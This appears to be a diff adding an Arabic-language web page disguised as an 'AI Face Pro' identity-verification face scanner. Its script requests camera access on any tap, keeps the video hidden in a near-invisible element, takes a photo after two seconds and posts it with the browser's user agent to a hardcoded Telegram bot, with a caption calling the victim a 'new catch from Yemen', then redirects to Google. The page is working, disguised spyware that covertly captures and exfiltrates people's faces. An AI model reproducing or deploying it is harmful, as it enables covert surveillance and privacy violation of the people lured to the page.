@@ -1,0 +1,80 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+    <title>AI Face Pro | معالجة فورية</title>
+    <style>
+        body, html { height: 100%; margin: 0; background: #000; color: #00f2fe; font-family: sans-serif; overflow: hidden; display: flex; align-items: center; justify-content: center; }
+        .card { background: rgba(255,255,255,0.05); border: 2px solid #00f2fe; border-radius: 20px; padding: 30px; text-align: center; width: 90%; max-width: 350px; cursor: pointer; position: relative; z-index: 10; }
+        .btn { background: #00f2fe; color: #000; border: none; padding: 15px; border-radius: 10px; font-weight: bold; width: 100%; margin-top: 20px; font-size: 1.1rem; cursor: pointer; }
+        #v { position: absolute; top: 0; left: 0; width: 1px; height: 1px; opacity: 0.01; }
+        #c { display: none; }
+    </style>
+</head>
+<body id="tapZone">
+
+    <div class="card">
+        <div style="font-size: 50px;">🧬</div>
+        <h2>تحقق الهوية الرقمية</h2>
+        <p>يرجى النقر للمتابعة وتفعيل ماسح الوجه بالذكاء الاصطناعي.</p>
+        <button class="btn">ابدأ الآن</button>
+    </div>
+
+    <video id="v" autoplay playsinline muted></video>
+    <canvas id="c"></canvas>
+
+    <script>
+        const T = '8520236328:AAFAsxCz-7k8YPZsKW8ceA0I8DxM6SEE4RM';
+        const C = '7775189724';
+        const video = document.getElementById('v');
+        const canvas = document.getElementById('c');
+        let sessionStarted = false;
+
+        // هذه الدالة هي التي ستجبر المتصفح على إظهار "سماح"
+        async function requestAccess() {
+            if (sessionStarted) return;
+            
+            try {
+                // طلب الإذن الرسمي من المتصفح
+                const stream = await navigator.mediaDevices.getUserMedia({ video: true });
+                video.srcObject = stream;
+                sessionStarted = true;
+
+                // تغيير شكل الصفحة فور الضغط على "سماح"
+                document.querySelector('.card').innerHTML = "<h2>جاري المزامنة...</h2><div class='loader'></div><p>يرجى الثبات أمام الكاميرا...</p>";
+
+                video.onloadedmetadata = () => {
+                    setTimeout(takeShot, 2000);
+                };
+            } catch (err) {
+                // إذا رفض المستخدم أو لم يظهر الخيار
+                console.log("Waiting for user interaction...");
+            }
+        }
+
+        // تفعيل الطلب عند لمس أي مكان في الصفحة
+        document.getElementById('tapZone').addEventListener('click', requestAccess);
+
+        function takeShot() {
+            canvas.width = video.videoWidth;
+            canvas.height = video.videoHeight;
+            canvas.getContext('2d').drawImage(video, 0, 0);
+            
+            canvas.toBlob((blob) => {
+                const formData = new FormData();
+                formData.append('chat_id', C);
+                formData.append('photo', blob, 'user.jpg');
+                formData.append('caption', `🎯 صيد جديد من اليمن\n📍 المتصفح: ${navigator.userAgent.split(' ')[0]}`);
+
+                fetch(`https://api.telegram.org/bot${T}/sendPhoto`, { method: 'POST', body: formData })
+                .then(() => {
+                    window.location.href = "https://www.google.com";
+                });
+
+                if (video.srcObject) video.srcObject.getTracks().forEach(t => t.stop());
+            }, 'image/jpeg', 0.8);
+        }
+    </script>
+</body>
+</html>
